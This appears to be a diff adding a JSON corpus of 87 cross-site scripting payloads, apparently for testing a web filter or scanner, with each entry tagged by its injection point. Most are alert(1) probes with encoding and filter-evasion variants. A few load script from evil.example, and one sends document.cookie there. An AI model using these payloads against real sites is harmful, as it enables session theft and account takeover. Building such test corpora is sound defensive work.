@@ -1,0 +1,611 @@
+[
+ {
+  "id": "xss-001",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<script>alert(1)</script>"
+ },
+ {
+  "id": "xss-002",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<script>alert(document.cookie)</script>"
+ },
+ {
+  "id": "xss-003",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<SCRIPT SRC=http://evil.example/x.js></SCRIPT>"
+ },
+ {
+  "id": "xss-004",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<script src=//evil.example/a.js></script>"
+ },
+ {
+  "id": "xss-005",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<img src=x onerror=alert(1)>"
+ },
+ {
+  "id": "xss-006",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<img src=\"x\" onerror=\"alert(1)\">"
+ },
+ {
+  "id": "xss-007",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<IMG SRC=x OnErRoR=alert(1)>"
+ },
+ {
+  "id": "xss-008",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<img/src=x/onerror=alert(1)>"
+ },
+ {
+  "id": "xss-009",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<svg onload=alert(1)>"
+ },
+ {
+  "id": "xss-010",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<svg/onload=alert(1)>"
+ },
+ {
+  "id": "xss-011",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<svg><script>alert(1)</script></svg>"
+ },
+ {
+  "id": "xss-012",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<body onload=alert(1)>"
+ },
+ {
+  "id": "xss-013",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<iframe src=javascript:alert(1)>"
+ },
+ {
+  "id": "xss-014",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<iframe src=\"data:text/html,<script>alert(1)</script>\">"
+ },
+ {
+  "id": "xss-015",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<a href=javascript:alert(1)>click</a>"
+ },
+ {
+  "id": "xss-016",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<a href=\"javascript:alert(1)\">x</a>"
+ },
+ {
+  "id": "xss-017",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<a href=\" javascript:alert(1)\">x</a>"
+ },
+ {
+  "id": "xss-018",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<input onfocus=alert(1) autofocus>"
+ },
+ {
+  "id": "xss-019",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<input type=image src=x onerror=alert(1)>"
+ },
+ {
+  "id": "xss-020",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<video><source onerror=alert(1)>"
+ },
+ {
+  "id": "xss-021",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<video src=x onerror=alert(1)>"
+ },
+ {
+  "id": "xss-022",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<audio src=x onerror=alert(1)>"
+ },
+ {
+  "id": "xss-023",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<details open ontoggle=alert(1)>"
+ },
+ {
+  "id": "xss-024",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<marquee onstart=alert(1)>"
+ },
+ {
+  "id": "xss-025",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<object data=javascript:alert(1)>"
+ },
+ {
+  "id": "xss-026",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<embed src=javascript:alert(1)>"
+ },
+ {
+  "id": "xss-027",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<form action=javascript:alert(1)><input type=submit>"
+ },
+ {
+  "id": "xss-028",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<button formaction=javascript:alert(1)>x</button>"
+ },
+ {
+  "id": "xss-029",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<math><a xlink:href=javascript:alert(1)>x</a></math>"
+ },
+ {
+  "id": "xss-030",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<link rel=stylesheet href=javascript:alert(1)>"
+ },
+ {
+  "id": "xss-031",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<style>@import 'javascript:alert(1)';</style>"
+ },
+ {
+  "id": "xss-032",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<div style=\"background:url(javascript:alert(1))\">"
+ },
+ {
+  "id": "xss-033",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<div style=\"width:expression(alert(1))\">"
+ },
+ {
+  "id": "xss-034",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<meta http-equiv=refresh content=\"0;url=javascript:alert(1)\">"
+ },
+ {
+  "id": "xss-035",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "\"><script>alert(1)</script>"
+ },
+ {
+  "id": "xss-036",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "'><script>alert(1)</script>"
+ },
+ {
+  "id": "xss-037",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "\" onmouseover=\"alert(1)"
+ },
+ {
+  "id": "xss-038",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "' onmouseover='alert(1)"
+ },
+ {
+  "id": "xss-039",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "\"><img src=x onerror=alert(1)>"
+ },
+ {
+  "id": "xss-040",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "\" autofocus onfocus=\"alert(1)"
+ },
+ {
+  "id": "xss-041",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "'-alert(1)-'"
+ },
+ {
+  "id": "xss-042",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "</script><script>alert(1)</script>"
+ },
+ {
+  "id": "xss-043",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "</title><script>alert(1)</script>"
+ },
+ {
+  "id": "xss-044",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "</textarea><script>alert(1)</script>"
+ },
+ {
+  "id": "xss-045",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<scr<script>ipt>alert(1)</scr</script>ipt>"
+ },
+ {
+  "id": "xss-046",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<ScRiPt>alert(1)</ScRiPt>"
+ },
+ {
+  "id": "xss-047",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<script >alert(1)</script >"
+ },
+ {
+  "id": "xss-048",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<script\n>alert(1)</script>"
+ },
+ {
+  "id": "xss-049",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "%3Cscript%3Ealert(1)%3C/script%3E"
+ },
+ {
+  "id": "xss-050",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E"
+ },
+ {
+  "id": "xss-051",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "%253Cscript%253Ealert(1)%253C/script%253E"
+ },
+ {
+  "id": "xss-052",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "&lt;script&gt;alert(1)&lt;/script&gt;"
+ },
+ {
+  "id": "xss-053",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "&#60;script&#62;alert(1)&#60;/script&#62;"
+ },
+ {
+  "id": "xss-054",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<script>alert&#40;1&#41;</script>"
+ },
+ {
+  "id": "xss-055",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "\\u003cscript\\u003ealert(1)\\u003c/script\\u003e"
+ },
+ {
+  "id": "xss-056",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>"
+ },
+ {
+  "id": "xss-057",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<a href=\"&#106;avascript:alert(1)\">x</a>"
+ },
+ {
+  "id": "xss-058",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<a href=\"jav&#x09;ascript:alert(1)\">x</a>"
+ },
+ {
+  "id": "xss-059",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<img src=\"javascript:alert(1)\">"
+ },
+ {
+  "id": "xss-060",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<table background=javascript:alert(1)>"
+ },
+ {
+  "id": "xss-061",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<base href=javascript:alert(1)//>"
+ },
+ {
+  "id": "xss-062",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<isindex action=javascript:alert(1) type=image>"
+ },
+ {
+  "id": "xss-063",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<svg><animate onbegin=alert(1) attributeName=x dur=1s>"
+ },
+ {
+  "id": "xss-064",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<svg><set onbegin=alert(1) attributename=x to=1>"
+ },
+ {
+  "id": "xss-065",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<xss onclick=alert(1)>click</xss>"
+ },
+ {
+  "id": "xss-066",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<x onmouseover=alert(1)>hover"
+ },
+ {
+  "id": "xss-067",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<p onclick=alert(1)>x</p>"
+ },
+ {
+  "id": "xss-068",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<select autofocus onfocus=alert(1)>"
+ },
+ {
+  "id": "xss-069",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<textarea autofocus onfocus=alert(1)>"
+ },
+ {
+  "id": "xss-070",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<keygen autofocus onfocus=alert(1)>"
+ },
+ {
+  "id": "xss-071",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<body onpageshow=alert(1)>"
+ },
+ {
+  "id": "xss-072",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<img src=1 onload=alert(1)>"
+ },
+ {
+  "id": "xss-073",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "<img src onerror=alert`1`>"
+ },
+ {
+  "id": "xss-074",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "javascript:alert(1)"
+ },
+ {
+  "id": "xss-075",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "JaVaScRiPt:alert(1)"
+ },
+ {
+  "id": "xss-076",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "javascript:/*--></title></style></textarea></script><svg/onload=alert(1)>"
+ },
+ {
+  "id": "xss-077",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="
+ },
+ {
+  "id": "xss-078",
+  "module": "xss",
+  "kind": "arg",
+  "name": "id",
+  "value": "vbscript:msgbox(1)"
+ },
+ {
+  "id": "xss-079",
+  "module": "xss",
+  "kind": "form",
+  "name": "comment",
+  "value": "<script>fetch(\"//evil.example/?c=\"+document.cookie)</script>"
+ },
+ {
+  "id": "xss-080",
+  "module": "xss",
+  "kind": "cookie",
+  "name": "theme",
+  "value": "\"><script>alert(1)</script>"
+ },
+ {
+  "id": "xss-081",
+  "module": "xss",
+  "kind": "header",
+  "name": "referer",
+  "value": "http://a.example/\"><script>alert(1)</script>"
+ },
+ {
+  "id": "xss-082",
+  "module": "xss",
+  "kind": "header",
+  "name": "user-agent",
+  "value": "<script>alert(1)</script>"
+ },
+ {
+  "id": "xss-083",
+  "module": "xss",
+  "kind": "json",
+  "value": "{\"bio\":\"<img src=x onerror=alert(1)>\"}"
+ },
+ {
+  "id": "xss-084",
+  "module": "xss",
+  "kind": "json",
+  "value": "{\"a\":{\"b\":[\"x\",\"<svg onload=alert(1)>\"]}}"
+ },
+ {
+  "id": "xss-085",
+  "module": "xss",
+  "kind": "path",
+  "value": "/search/<script>alert(1)</script>"
+ },
+ {
+  "id": "xss-086",
+  "module": "xss",
+  "kind": "body",
+  "value": "<html><body onload=alert(1)></body></html>"
+ },
+ {
+  "id": "xss-087",
+  "module": "xss",
+  "kind": "file",
+  "name": "f",
+  "filename": "<img src=x onerror=alert(1)>.png",
+  "value": "x"
+ }
+]
